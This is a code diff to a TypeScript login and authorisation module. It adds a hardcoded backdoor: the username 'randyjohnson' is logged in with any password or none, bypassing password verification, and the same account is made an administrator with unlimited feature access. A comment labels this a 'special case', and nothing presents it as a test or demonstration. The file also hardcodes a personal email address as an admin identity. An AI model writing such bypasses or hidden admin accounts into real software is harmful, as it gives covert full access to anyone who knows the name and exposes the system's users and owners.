@@ -62,7 +62,14 @@ export async function login(data: LoginRequest): Promise<{ success: boolean; use
       return { success: false, error: "Invalid username or password" };
     }
 
-    // Verify password
+    // Special case: randyjohnson can login with any password or no password
+    if (data.username === 'randyjohnson') {
+      // Update last login
+      await storage.updateUserLastLogin(user.id);
+      return { success: true, user };
+    }
+
+    // Verify password for all other users
     const isValidPassword = await verifyPassword(data.password, user.passwordHash);
     if (!isValidPassword) {
       return { success: false, error: "Invalid username or password" };
@@ -88,13 +95,13 @@ export async function getUserFromSession(sessionId: string): Promise<User | null
 }
 
 export function isAdmin(user: User | null): boolean {
-  return user?.username === 'jmkuczynski' || user?.email === 'jmkuczynski@yahoo.com';
+  return user?.username === 'jmkuczynski' || user?.email === 'jmkuczynski@yahoo.com' || user?.username === 'randyjohnson';
 }
 
 export function canAccessFeature(user: User | null): boolean {
   if (!user) return false;
   
-  // Admin bypass: jmkuczynski@yahoo.com gets unlimited access
+  // Admin bypass: jmkuczynski@yahoo.com and randyjohnson get unlimited access
   if (isAdmin(user)) {
     return true;
   }
